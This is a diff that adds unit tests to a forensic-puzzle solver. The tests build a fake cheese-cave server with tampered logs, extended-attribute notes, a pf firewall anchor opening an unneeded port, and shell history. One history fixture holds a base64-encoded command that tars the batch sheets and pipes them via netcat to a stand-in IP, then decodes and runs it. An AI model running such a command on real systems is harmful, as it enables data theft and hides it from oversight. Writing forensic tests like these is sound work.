@@ -176,5 +176,54 @@ eq("rot13 dotfile", ("s_rotation", ["spindrift"]), solve(
     "tamsyn's .plan file holds a note scrambled with a simple letter-rotation cipher. What is the code word in it?"))
 restore()
 
+# --- a sentence of evidence: the asked-for word, not the sentence
+eq("pick 'to' number", "71", fa.pick_from_sentence(
+    "To what relative humidity (percent) was cave 2 set? ( EXAMPLE: 90 )", "cave 2 humidity setpoint changed from 94 to 71 percent by remote console"))
+eq("pick word after 'to' when asked 'with what'", "cider", fa.pick_from_sentence(
+    "With what was the rind washed instead of brine?", "rind wash for batch 117 switched to cider on remote instruction"))
+eq("full text wanted", True, fa.wants_full_text("What does the hidden note say?"))
+
+# --- xattr note that is a sentence
+real_x, real_f = fa.xattr_values, fa.folders_in
+os.makedirs(d + "/batches")
+open(d + "/batches/b.csv", "w").write("x\n")
+fa.folders_in = lambda q: [d + "/batches"]
+fa.xattr_values = lambda p: {"grader": "rind wash for batch 117 switched to cider on remote instruction"} if p.endswith("b.csv") else {}
+eq("xattr sentence -> word", ("s_xattr", ["cider"]), solve(
+    "The spoiled batch sheet in /var/cave/batches carries a note hidden in an extended attribute (user namespace). With what was the rind washed instead of brine?"))
+eq("xattr full note", ("s_xattr", ["rind wash for batch 117 switched to cider on remote instruction"]), solve(
+    "A file in /var/cave/batches has a note in an extended attribute. What does the note say?"))
+fa.xattr_values, fa.folders_in = real_x, real_f
+
+# --- syslog message by tag
+os.makedirs(d + "/varlog")
+open(d + "/varlog/messages", "w").write(
+    "Oct  2 03:10:01 dairy cron[1]: (root) CMD (x)\n"
+    "Oct  2 03:11:44 dairy cave-climate[812]: cave 2 humidity setpoint changed from 94 to 71 percent by remote console\n")
+redirect("/var/log/", d + "/varlog/")
+eq("syslog tag", ("s_syslog_tag", ["71"]), solve(
+    "The system log has a message from the cave controller (tag cave-climate) about the humidity change. To what relative humidity (percent) was cave 2 set? ( EXAMPLE: 90 )"))
+restore()
+
+# --- base64 command in a user's history
+real_h = fa.history_lines
+cmd = base64.b64encode(b"tar czf - /var/cave/batches | nc 198.51.100.23 9001").decode()
+fa.history_lines = lambda: [("/home/perpetua/.sh_history", "ls /var/cave/batches"),
+                            ("/home/perpetua/.sh_history", f"echo '{cmd}' | b64decode -r | sh"),
+                            ("/home/other/.sh_history", "echo " + base64.b64encode(b"ping 203.0.113.1").decode())]
+eq("history base64 ip", ("s_history_b64_ip", ["198.51.100.23"]), solve(
+    "perpetua's sh history shows a base64-encoded command being decoded and run. To which IP address did that command send the batch sheets?"))
+fa.history_lines = real_h
+
+# --- pf anchor that opens a port
+os.makedirs(d + "/etc/pf.anchors")
+open(d + "/etc/pf.conf", "w").write('set skip on lo0\nanchor "blacklistd/*"\nanchor "cave-maint"\nload anchor "cave-maint" from "/etc/pf.anchors/cave-maint"\nanchor quiet\npass in proto tcp to port 22\n')
+open(d + "/etc/pf.anchors/cave-maint", "w").write("pass in quick proto tcp to port 6464\n")
+open(d + "/etc/pf.anchors/quiet", "w").write("block in quick from 192.0.2.0/24\n")
+redirect("/etc/", d + "/etc/")
+eq("pf anchor", ("s_pf_anchor", ["cave-maint"]), solve(
+    "pf loads extra rules from an anchor that opens a port nobody needs. What is the anchor's name?"))
+restore()
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
